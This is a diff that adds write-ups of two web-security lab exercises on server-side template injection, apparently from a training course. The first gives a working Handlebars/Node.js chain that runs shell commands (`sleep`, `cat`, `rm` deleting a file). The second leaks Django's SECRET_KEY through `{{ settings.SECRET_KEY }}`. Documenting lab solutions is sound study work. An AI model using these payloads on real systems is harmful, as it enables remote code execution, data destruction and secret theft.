@@ -157,9 +157,70 @@ The `template` POST parameter is rendered server-side by FreeMarker, so `${}` ex
 <details>
 <summary>4. Exploiting unknown template languages</summary>
 
-Status: Todo (not done yet).
+**What I did:**
 
-Screenshots: none yet.
+1. Baseline: `GET /?message=Unfortunately%20this%20product%20is%20out%20of%20stock` is reflected verbatim on the page as `Unfortunately this product is out of stock` (`200 OK`). The `message` value reaches the page text — the question is whether the server evaluates it as a template or only prints it.
+2. Fingerprinted the unknown engine with one probe containing openings for several template languages: `GET /?message=${{<%[%'"}}%\`. The response was `500 Internal Server Error` with a Handlebars parser stack trace (see **Why it worked**), so the engine is **Handlebars on Node.js**, not ERB/Jinja2/Twig/Freemarker.
+3. Built the documented Handlebars chain (plain text below), URL-encoded every character with the encoder (`{` → `%7B`, `#` → `%23`, `"` → `%22`, space → `%20`, CRLF → `%0D%0A`, `/` → `%2F`, `;` → `%3B`), and put the encoded result in `message`. A `wrtz` prefix marks where the message is reflected in the rendered output.
+4. Tested execution blindly first: kept the chain unchanged and used `exec('sleep 10')` as the command. Burp recorded `Done 10,925 bytes | 10,283 millis` — a ~10.3 s response for a normally instant page, proving the server ran the injected JavaScript even though `exec` itself only renders back intermediate objects (`2`, `[object Object]`, `function Function() { [native code] }`).
+5. Swapped only the command inside the same `exec('...')` slot to `cat /home/carlos/morale.txt` and resent the encoded chain.
+6. Swapped the command again to `rm /home/carlos/morale.txt` and resent — `/home/carlos/morale.txt` is deleted on the server.
+
+Plain-text chain sent in steps 4–6 (only the `exec` argument changes):
+
+```
+wrtz{{#with "s" as |string|}}
+  {{#with "e"}}
+    {{#with split as |conslist|}}
+      {{this.pop}}
+      {{this.push (lookup string.sub "constructor")}}
+      {{this.pop}}
+      {{#with string.split as |codelist|}}
+        {{this.pop}}
+        {{this.push "return require('child_process').exec('sleep 10'); "}}
+        {{this.pop}}
+        {{#each conslist}}
+          {{#with (string.sub.apply 0 codelist)}}
+            {{this}}
+          {{/with}}
+        {{/each}}
+      {{/with}}
+    {{/with}}
+  {{/with}}
+{{/with}}
+```
+
+Encoded form starts with: `wrtz%7B%7B%23with%20%22s%22%20as%20%7Cstring%7C%7D%7D%0D%0A...` and the final command appears in the request as `exec('rm%20%2Fhome%2Fcarlos%2Fmorale.txt')`.
+
+**Why it worked:**
+
+The `500` probe response leaked the engine directly:
+
+```
+/opt/node-v19.8.1-linux-x64/lib/node_modules/handlebars/dist/cjs/handlebars/compiler/parser.js:267
+Error: Parse error on line 1:
+${{<%[%'"}}%\
+Expecting 'ID', 'STRING', 'NUMBER', 'BOOLEAN', 'UNDEFINED', 'NULL', 'DATA', got 'INVALID'
+Node.js v19.8.1
+```
+
+The `message` value is inserted into a Handlebars template and evaluated. The documented chain escapes the template context in stages: `string.sub` reaches a built-in String function, and `(lookup string.sub "constructor")` resolves to that function's `constructor` — the global `Function` constructor (`function Function() { [native code] }` in the output). The `push`/`pop` steps assemble two lists: `conslist` (carrying the `Function` constructor) and `codelist` (carrying the JavaScript snippet `return require('child_process').exec('<COMMAND>');`). `{{#each conslist}}` with `(string.sub.apply 0 codelist)` then builds and runs a new function from that snippet, so `require('child_process').exec(...)` executes shell commands as the server user. Because `exec` returns a child-process object instead of printing stdout into the page, execution is proven by timing: `sleep 10` turned an instant response into `10,283 millis`. Changing only the command string moves the same chain from `sleep 10` to `cat` to `rm`.
+
+**Screenshots:**
+
+![Burp — baseline GET message reflected as out of stock text](images/04-exploiting-unknown-template-languages/01-baseline-message-out-of-stock.png)
+
+![Burp — baseline response is 200 with the plain message](images/04-exploiting-unknown-template-languages/02-baseline-response-200-plain-message.png)
+
+![Burp — unknown-syntax probe returns Handlebars parser error on Node.js](images/04-exploiting-unknown-template-languages/03-fingerprint-probe-handlebars-parse-error.png)
+
+![Encoder — plain Handlebars payload with sleep 10 URL-encoded for the message parameter](images/04-exploiting-unknown-template-languages/04-url-encode-handlebars-payload-sleep-10.png)
+
+![Burp — exec sleep 10 payload, response after 10283 millis](images/04-exploiting-unknown-template-languages/05-exec-sleep-10-response-10283-millis.png)
+
+![Burp — same Handlebars chain with exec cat morale.txt](images/04-exploiting-unknown-template-languages/06-exec-cat-home-carlos-morale-txt.png)
+
+![Burp — same Handlebars chain with exec rm morale.txt](images/04-exploiting-unknown-template-languages/07-exec-rm-home-carlos-morale-txt.png)
 
 </details>
 
@@ -168,9 +229,34 @@ Screenshots: none yet.
 <details>
 <summary>5. Information disclosure through user-supplied objects</summary>
 
-Status: Todo (not done yet).
+**What I did:**
 
-Screenshots: none yet.
+1. Logged in as `content-manager`, opened the **Snow Delivered To Your Door** product (`$58.80`), and clicked **Edit template**. The `Template:` field holds the product description HTML (`<p>By Steam Train Direct From The North Pole</p>...`); submitting it sends `POST /product/template?productId=1` with `template=...&template-action=preview`.
+2. Fingerprinted the engine with the multi-language probe `${{<%[%'"}}%\` in `template`. The response was `500` with a Django traceback — `TemplateSyntaxError: Could not parse the remainder` from `/usr/local/lib/python2.7/dist-packages/django/template/base.py`. The engine is the **Django template engine** (Python 2.7).
+3. Sent `{% debug %}` as the whole template. The response (`74,767 bytes`) dumps the full render context. The relevant entries are the intended one — `product: {'name': 'Snow Delivered To Your Door', 'price': '$58.80', 'stock': ...}` — and the unintended one: `settings: <LazySettings "None">`, on top of the built-in context layer (`False`/`None`/`True`, imported modules).
+4. Sent `{{ settings.SECRET_KEY }}` as the whole template. The response returns the actual `SECRET_KEY` value (visible in the last screenshot).
+
+**Why it worked:**
+
+The editable template text is compiled and rendered by Django instead of being treated as plain description data, so `{{ ... }}` variable expressions and `{% ... %}` tags in it execute in the server-side render context. That context carries more than the product description needs: alongside `product` it also exposes Django's `settings` object (`<LazySettings "None">` in the `{% debug %}` dump). Django variable resolution follows attributes, so `{{ settings.SECRET_KEY }}` walks from the exposed `settings` object straight to its `SECRET_KEY` attribute and prints it — information disclosure through an object that was placed in the template context but never meant to be reachable from user-supplied template text.
+
+**Screenshots:**
+
+![Login page as content-manager](images/05-information-disclosure-user-supplied-objects/01-login-content-manager.png)
+
+![My account — content-manager](images/05-information-disclosure-user-supplied-objects/02-my-account-content-manager.png)
+
+![Product list — Snow Delivered To Your Door](images/05-information-disclosure-user-supplied-objects/03-product-list-snow-delivered.png)
+
+![Product detail — Snow Delivered To Your Door with Edit template](images/05-information-disclosure-user-supplied-objects/04-product-detail-snow-edit-template.png)
+
+![Edit template — product description HTML in the Template field](images/05-information-disclosure-user-supplied-objects/05-edit-template-product-description.png)
+
+![Burp — fingerprint probe returns Django TemplateSyntaxError](images/05-information-disclosure-user-supplied-objects/06-fingerprint-probe-django-template-syntax-error.png)
+
+![Burp — debug tag dumps the full template context including settings](images/05-information-disclosure-user-supplied-objects/07-debug-tag-dumps-template-context.png)
+
+![Burp — settings.SECRET_KEY returns the secret key value](images/05-information-disclosure-user-supplied-objects/08-settings-secret-key-disclosed.png)
 
 </details>
 
